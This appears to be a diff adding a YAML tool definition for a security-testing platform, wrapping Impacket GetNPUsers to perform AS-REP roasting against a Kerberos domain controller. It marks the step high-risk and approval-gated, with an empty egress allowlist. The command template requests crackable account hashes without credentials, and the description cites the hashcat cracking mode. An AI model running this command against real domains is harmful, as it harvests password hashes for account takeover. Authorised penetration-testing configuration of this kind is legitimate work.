@@ -1,0 +1,30 @@
+tool_id: impacket_getnpusers
+version: "1.0.0"
+category: auth
+phase: exploitation
+risk_level: high
+requires_approval: true
+default_timeout_s: 900
+cpu_limit: "1"
+memory_limit: "1Gi"
+seccomp_profile: runtime/default
+network_policy:
+  name: auth-bruteforce
+  egress_allowlist: []
+  dns_resolvers:
+    - "1.1.1.1"
+    - "9.9.9.9"
+image: "argus-kali-network:latest"
+command_template:
+  - "sh"
+  - "-c"
+  - "impacket-GetNPUsers {domain}/ -dc-ip {dc} -no-pass -request -outputfile {out_dir}/asrep.txt"
+parse_strategy: text_lines
+evidence_artifacts:
+  - "/out/asrep.txt"
+cwe_hints:
+  - 287
+  - 521
+owasp_wstg:
+  - "WSTG-ATHN-03"
+description: "Impacket GetNPUsers — AS-REP roasting (§11 Tools v2): UNAUTHENTICATED enumeration of accounts without Kerberos pre-auth, requesting $krb5asrep$ hashes (crack with hashcat -m 18200). Only {domain}/{dc} are required (from scan options target_credentials); no bind credentials needed by design. APPROVAL REQUIRED: still hits the KDC and lights up domain audit logs."
